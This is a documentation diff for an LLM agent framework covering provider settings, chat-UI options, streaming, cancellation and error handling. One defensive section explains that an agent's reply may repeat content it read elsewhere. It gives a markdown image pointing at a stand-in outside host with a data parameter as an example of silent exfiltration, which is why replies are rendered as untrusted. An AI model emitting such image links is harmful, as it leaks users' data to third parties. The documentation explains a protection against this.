@@ -79,7 +79,15 @@ PRAXEON_OPENROUTER_API_KEY=sk-or-...
 
 Notes:
 
-- Impls: `anthropic`, `openai`, `ollama`, `openrouter`, `meta`.
+- Impls: `anthropic`, `openai`, `ollama`, `openrouter`, `meta`, `openai-responses`.
+- `openai-responses` is OpenAI's Responses API (`/v1/responses`), as the class
+  `praxeon/llm:openai-responses` (#1373). OpenAI's GPT-6 models refuse function tools on Chat
+  Completions, which `openai` uses, so an agent with tools on those models needs this one. Its
+  variables are `PRAXEON_OPENAI_RESPONSES_API_KEY` (required), `PRAXEON_OPENAI_RESPONSES_MODEL`
+  (default `gpt-6.2-astra`), `PRAXEON_OPENAI_RESPONSES_BASE_URL` (default
+  `https://api.openai.com/v1`), `PRAXEON_OPENAI_RESPONSES_EXTRA_BODY` and
+  `PRAXEON_OPENAI_RESPONSES_REASONING_EFFORT`. `PRAXEON_OPENAI_*` is not read, so an app that
+  uses both of OpenAI's APIs sets the key under both prefixes. See "OpenAI's Responses API" in §8.
 - `meta` is Meta's Model API (Muse Wonder). Its variables are `PRAXEON_META_API_KEY`
   (required), `PRAXEON_META_MODEL` (default `muse-wonder-1.0`) and `PRAXEON_META_BASE_URL`
   (default `https://api.meta.ai/v1`). Meta's API accepts only `tool_choice: "auto"`, so on
@@ -90,6 +98,29 @@ Notes:
   as the tool-call path. On `meta`, a recursive schema is refused with
   `praxeon/llm:unsendable-schema` before anything is sent, because Meta returns HTTP 400 for one. Its models reason before they
   answer, and the reasoning counts against `max_tokens`.
+- On `anthropic`, Claude Opus 5.5, Claude Sonnet 5.5, Claude Fable 5.1 and 5.2 and Claude Mythos
+  5.1 and 5.2 refuse a forced tool choice with HTTP 400, as Anthropic documents (#1370). For
+  these models, the ids in `praxeon/llm::+anthropic-no-forced-tool-choice-models+`, matched by
+  prefix:
+  - `supports-tool-choice-p` is false, so a forced choice passed to `complete` signals
+    `praxeon/conditions:tool-choice-unsupported` before anything is sent.
+  - `honours-tool-choice-none-p` stays true, because `:none` is still accepted.
+  - `generate-structured` sends the spec's schema as `output_config.format`, Anthropic's
+    structured outputs, and reads the JSON object in the reply's text. Validation, conditions
+    and restarts are the same as on the tool-call path.
+  - Anthropic refuses some schema keywords there, so the schema sent is a copy:
+    `minimum`, `maximum`, `multipleOf`, `minLength`, `maxLength`, `maxItems`, `uniqueItems` and
+    a `minItems` above 1 are moved into the field's description, and an object with
+    `properties` gets `additionalProperties: false`. The spec's own validators still check
+    those constraints, as on the tool-call path, where Anthropic does not enforce them either.
+  - A schema that cannot be sent that way is refused with `praxeon/llm:unsendable-schema`
+    before anything is sent: a recursive one, `oneOf`, `not`, a `$ref` outside the schema, an
+    object with no `properties` or with `patternProperties`, or `additionalProperties` other
+    than false.
+
+  Older models, such as Claude Sonnet 5 and Claude Opus 5, keep the forced tool call.
+  An `output_config` the app sends through `:extra-body`, such as `effort`, is kept, and the
+  format is added to it.
 - Every var can be **shared** (`PRAXEON_LLM_MODEL`, `PRAXEON_LLM_API_KEY`, …) or
   **per-provider** (`PRAXEON_<IMPL>_MODEL`, `PRAXEON_<IMPL>_API_KEY`, …). The
   per-provider form wins, so you can keep several providers configured and switch
@@ -211,6 +242,127 @@ by passing `:dictionary` + `:intro`/`:footer`/`:responder` to `praxeon/web:start
 which is how any client app customizes the generic chat UI. The turn runs through
 Elise's `respond`, so the **crisis guardrail applies in the browser exactly as in
 the CLI**.
+
+### Images and links in the agent's replies
+
+The chat page renders the agent's replies as untrusted text (#1119). An image in a reply shows
+as its alt text and is not fetched, and a link shows as its text, with no `href`. A reply can
+repeat text the agent read somewhere else, such as a web page or a document, and a browser
+fetches an image as soon as it is shown, without a click. A reply holding
+`![x](https://elsewhere.example/?d=...)` would otherwise send that request from the reader's
+machine. In a desktop webview, following a link replaces the app's own page with the linked one.
+
+The user's own messages still render images and links. An app whose agent's replies are trusted
+passes `:trusted-replies t` to `praxeon/web:start`, `serve-forever` or `make-app`. An app that
+renders the bubbles itself passes the same options to `hyperion/markdown:render` through
+`praxeon/chat-ui:assistant-bubble` and `user-bubble`: `:images` (`t` or `nil`) and `:links`
+(`t` or `:text`). `assistant-bubble` defaults to `:images nil :links :text`, and `user-bubble`
+to `:images t :links t`.
+
+### The reply as it is written, and the Stop button
+
+While a model call streams, the chat page shows the text the model has written so far in the
+agent's bubble (#1339). Each page update, by poll or by the event stream, carries it as a
+`#px-draft` element at the end of `#chat`, and deletes the previous one first. When the turn ends,
+the finished reply is added as usual and the draft is removed. Nothing in the draft is saved: it
+is not a transcript item, and a page loaded later shows only finished replies.
+
+`make-app`, `start` and `serve-forever` take `:stream-text`. With `:auto`, the default, the draft
+is shown only when the app gives no `:responder`. A responder can change the reply after the model
+wrote it, as a crisis guardrail or a translator does, and then the draft would show text the
+reader was never meant to see. Pass `t` to show it with a responder whose reply is the model's
+text, or `nil` to never show it.
+
+While a turn runs, the composer shows a Stop button. It posts to `/api/cancel`, which cancels the
+turn through `praxeon/actor:*turn-cancel*`: the provider's connection is closed, no reply is
+published, and the transcript records the turn as ended with the outcome `:cancelled`, shown as
+"Stopped.". A custom responder that calls `run-turn` is stopped the same way, because the app
+binds `*turn-cancel*` around it. A responder that does its own model calls without `run-turn`
+stops only when its code checks `praxeon/actor:turn-cancelled-p`. A message sent while another
+turn runs waits for that turn and cannot be stopped until it starts. A JSON client posts to
+`/api/cancel` with `Accept: application/json` and gets `{"cancelled": true}`, or `false` when no
+turn was running. An app that renders its own page adds the button with
+`(praxeon/chat-ui:composer :cancel-action "/api/cancel")`.
+
+### Using the composer in an app's own page
+
+An app that renders the chat parts in its own page uses `praxeon/chat-ui:composer` for the
+message form (#1335). The form clears the box only after its post succeeds, so a message the app
+refuses, for example with a 409 when a usage limit is reached, stays in the box for the writer.
+The keywords, each defaulting to the form praxeon/web uses:
+
+- `:action`, the route the form posts to, `/api/message` by default.
+- `:label`, a visible label for the box; `:placeholder`, its placeholder text, `nil` for none;
+  `:autofocus`, true unless `:disabled`; `:maxlength`, a limit on the message's length.
+- `:hidden-fields`, a list of `(name . value)` strings sent with each message, such as
+  `'(("project" . "p-7") ("doc" . "d-3"))`. The name `"message"` is refused, because it is the box.
+- `:hx-target`, `:hx-swap` and `:hx-include`, the form's htmx attributes. `:hx-swap` is `"none"`
+  by default, because praxeon/web's response has nothing to show. An app whose response is the
+  rendered message passes, for example, `:hx-target "#log" :hx-swap "beforeend"`.
+- `:cancel-action`, the route of the Stop button described above, with no button by default.
+
+### Drawing the bubbles yourself
+
+An app that wants different markup in a bubble, such as an avatar, a timestamp, sources under a
+reply or buttons on a proposal, passes `:render-item` to `make-app`, `start` or `serve-forever`
+(#1340). It is called with the agent's name and a copy of each transcript item, and returns the
+item's HTML as a string, or `nil` to keep the default bubble:
+
+```lisp
+(praxeon/web:start
+ :agent agent
+ :render-item (lambda (agent-name item)
+                (when (eq (getf item :kind) :assistant)
+                  (format nil "<div class=\"my-reply\">~A</div>"
+                          (praxeon/chat-ui:assistant-bubble agent-name (getf item :text))))))
+```
+
+The items are plists: `(:kind :user :turn n :text text)`, `(:kind :assistant :turn n :text text)`
+and `(:kind :turn-ended :turn n :outcome outcome)`, with `:message` when the outcome is `:error`.
+The page, the poll and the event stream all draw items through the renderer. The reply shown
+while the model writes it is not an item and keeps the default bubble.
+
+What the renderer returns goes into the page unescaped. A renderer that writes a message's text
+into its own HTML escapes it first. One that calls `praxeon/chat-ui:assistant-bubble` passes
+`:images` and `:links` itself, as described under "Images and links in the agent's replies",
+because `:trusted-replies` applies only to the default bubbles.
+
+### The chat as a JSON service, with no page
+
+An app that builds its own front end, in another framework or on another server, passes
+`:surface :service` to `make-app`, `start` or `serve-forever` (#1338). The server then serves no
+page, and these routes on the same conversations, turn runner and authentication as the page:
+
+- `POST /api/conversations` answers `{"id": ID, "cursor": N}`: the id of the request's
+  conversation, created if it has none, and the index just past what its transcript holds so far.
+  A request selects its conversation the way it does for the page: by its grant's principal, by
+  `:conversation-key`, or the one shared conversation.
+- `POST /api/conversations/ID/messages` with `{"message": "..."}` (or a form field `message`)
+  starts the turn on its own thread and answers `202` at once with `{"cursor": N}`, the index just
+  past the message.
+- `GET /api/conversations/ID/events?after=N` answers the items from index `N` on:
+  `{"items": [...], "cursor": N, "running": true|false, "draft": "..."|null}`. Each item has the
+  keys of a transcript item: `kind` (`"user"`, `"assistant"` or `"turn-ended"`), `turn`, `text`,
+  and on a `turn-ended` item `outcome` (`"ok"`, `"error"`, ...) and, for an error, `message`.
+  `draft` is the reply the model is writing, while it writes it. Poll again from the `cursor`
+  the answer gave.
+- `GET /api/conversations/ID/events` without `after`, on a server started with
+  `:transport :sse`, is a Server-Sent Events stream of the same objects, from index 0 or from the
+  `Last-Event-ID` a reconnecting client sends. Each event's id is its cursor. A server that polls
+  answers this form with `400`.
+
+An id that is not the request's conversation, for example one replaced after it was idle,
+answers `404`, and the client calls `POST /api/conversations` again. With `:grant-verifier`,
+every route needs the `Authorization: Session ID` header from `POST /embed/session`; a browser's
+`EventSource`, which cannot send headers, opens the stream with `?ticket=` from
+`POST /embed/stream-ticket`. `POST /api/message` (blocking, for JSON) and `POST /api/cancel`
+are served on every surface.
+
+`:surface :both` serves the page and the service together; `:ui`, the default, serves only the
+page. `:embed-origins` needs the page, so it is refused with `:service`. `serve-forever` reads
+the surface from the command line unless it is given one: `--service` selects `:service`,
+`--server` `:ui`, and both together `:both`; with neither, it is `:ui`. An app whose own command
+line already uses `--service` or `--server` for something else passes `:surface` explicitly.
 
 ### Talk to Elise in your language
 
@@ -482,6 +634,91 @@ PRAXEON_OPENAI_EXTRA_BODY='{"store": false}'
   upstream provider that meets a routing restriction, the request fails as any refused request
   does, with `praxeon/conditions:provider-request-failed`, whose status, error code and body say
   why. praxeon has no separate condition for that case.
+
+### When a provider refuses a request (`provider-request-failed-body`)
+
+A request the service refuses, such as a 400, signals `praxeon/conditions:provider-request-failed`.
+Its report, which praxeon also logs, gives the HTTP status, the service's error type and code, and
+the length of the response body, for example `HTTP 400, INVALID_ARGUMENT, code 400, a response
+body of 132 characters`. It never includes the body or the service's message, because either can
+quote the request, and the request can hold the conversation (#719). The service's explanation is
+on the condition, as `provider-request-failed-body`:
+
+```lisp
+(handler-case (praxeon/llm:complete provider messages)
+  (praxeon/conditions:provider-request-failed (c)
+    (format *error-output* "~&The provider refused the request: ~A~%"
+            (praxeon/conditions:provider-request-failed-body c))))
+```
+
+The body is the response text as the service sent it, or NIL when no response came, as when the
+connection failed. Show it to a developer; do not write it to a log. The error type and code are
+also on the condition, as `provider-request-failed-error-type` and
+`provider-request-failed-error-code`. They are read from Anthropic's and OpenAI's error objects,
+and from the array that Google's OpenAI-compatible endpoint sends, where the type is Google's
+`status`, such as `INVALID_ARGUMENT`.
+
+### Tool calls that carry `extra_content` (Gemini)
+
+Google's OpenAI-compatible endpoint (`:impl "openai"` with
+`https://generativelanguage.googleapis.com/v1beta/openai` as the base URL) puts the model's thought
+signature in each tool call's `extra_content`. It answers 400 to the next request when a tool call
+comes back without it. praxeon keeps a tool call's `extra_content` as the server sent it, as
+`praxeon/llm:tool-call-extra-content` on the call and `:extra-content` on the history's tool-use
+part, and sends it back unchanged with that call on every later request (#1368). An app that
+stores an agent's history and reads it back has to keep the `:extra-content` key on those parts.
+
+### OpenAI's reasoning effort (`:reasoning-effort`)
+
+`openai-compatible` sends `reasoning_effort` when it is given one, and only then (#1373):
+
+```lisp
+(make-instance 'praxeon/llm:openai-compatible :impl "openai" :model "gpt-5.6-sol"
+                                              :reasoning-effort "none")
+```
+
+or, for a provider made from the environment, `PRAXEON_OPENAI_REASONING_EFFORT=none`, read like
+the other settings (`PRAXEON_<ROLE>_REASONING_EFFORT`, then `PRAXEON_<IMPL>_REASONING_EFFORT`,
+then `PRAXEON_LLM_REASONING_EFFORT` for the shared backend).
+
+- The value is a string, sent as it is. praxeon does not check it against a list, because the
+  values a model accepts differ per model; the service's 400 says which it takes. A value that is
+  not a string signals `praxeon/conditions:invalid-provider-setting` when the provider is made.
+- Without it, the request is the one sent before.
+- `reasoning_effort` is a field praxeon builds, so `:extra-body` cannot set it.
+- On OpenAI's Chat Completions, some reasoning models refuse function tools unless
+  `reasoning_effort` is `"none"`, and the GPT-6 models refuse `"none"` as well. This is a
+  consuming app's measurement of 2026-11-28, not praxeon's. Those models need OpenAI's Responses
+  API for tools, which is the second half of #1373.
+### OpenAI's Responses API (`openai-responses`)
+
+`praxeon/llm:openai-responses` speaks OpenAI's Responses API (#1373). It takes the same settings
+as `openai-compatible` (`:model`, `:api-key`, `:base-url`, `:extra-body`, `:reasoning-effort`,
+`:stay-local`), read under `PRAXEON_OPENAI_RESPONSES_*`.
+
+- **The history stays in praxeon.** Every request sends `store: false` and the whole conversation,
+  and never `previous_response_id`, which would keep the conversation on OpenAI's servers.
+  `:extra-body` cannot set `store`, `include`, `reasoning` or `previous_response_id`.
+- **Reasoning items go back.** A reasoning model returns reasoning items with their
+  `encrypted_content`, and they have to be sent back in their places on the requests that follow
+  within a tool loop. praxeon keeps them with the tool call they came before, as
+  `praxeon/llm:tool-call-provider-items` and `:provider-items` on the history's tool-use part,
+  together with the `function_call` item itself, and sends them back unchanged. An app that stores
+  an agent's history and reads it back has to keep `:provider-items`. A reasoning item before a
+  final text answer is not sent back.
+- **`:reasoning-effort`** is sent as `reasoning: {"effort": ...}`, only when set.
+- **Tools and tool choice** work as on the chat path, as do streaming and the usage counts. A
+  refused request signals `provider-request-failed` with the body on the condition. A stream that
+  ends without its `response.completed` event signals too.
+- **Structured output:** `generate-structured` forces a tool call, as on `openai-compatible`,
+  and `complete-with-schema` sends the schema as `text.format`. Nobody has checked whether the
+  GPT-6 models accept a forced function on the Responses API. If they refuse it, the failure is an
+  HTTP 400 on the first structured call.
+
+The wire format comes from OpenAI's API reference and guides, read on 2026-11-28. No request was
+sent to OpenAI to check it. Two things are assumed, because the documentation read did not show
+them: whether a stream sends `event:` lines and ends with `data: [DONE]` (both forms are read),
+and the exact body of a 400.
 
 ### The output limit (`:max-tokens`)
 
